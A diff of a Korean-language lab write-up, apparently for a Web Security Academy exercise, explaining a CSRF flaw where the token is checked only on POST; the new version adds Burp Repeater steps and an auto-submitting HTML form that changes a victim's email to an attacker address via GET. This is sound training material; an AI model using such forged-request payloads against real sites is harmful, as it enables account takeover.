@@ -12,12 +12,21 @@
 
 ## 풀이
 
-요청을 GET으로 보내면 토큰을 검사하지 않는다.
+CSRF 토큰이 POST에서만 검증되고 GET에서는 검증되지 않는다.
 
+1. 로그인 후 이메일 변경 요청을 Repeater로 보내 `csrf` 값을 바꾸면 거부됨을 확인.
+2. "Change request method"로 GET으로 바꾸면 토큰이 더 이상 검증되지 않음을 확인.
+3. GET 기반 CSRF PoC를 만들어(토큰 없이) 자동 제출:
+
+```html
+<form action="https://YOUR-LAB-ID.web-security-academy.net/my-account/change-email">
+  <input type="hidden" name="email" value="attacker@evil.net">
+</form>
+<script>document.forms[0].submit();</script>
 ```
-<img src="https://VICTIM/my-account/change-email?email=attacker@evil.com">
-```
+
+4. 이메일을 내 것과 다르게 두고 저장·전달.
 
 ## 포인트
 
-- 메서드에 따라 검증이 갈리는 구현 결함.
+- 메서드별로 토큰 검증이 갈리면, 검증 없는 메서드(GET)로 CSRF 성립.
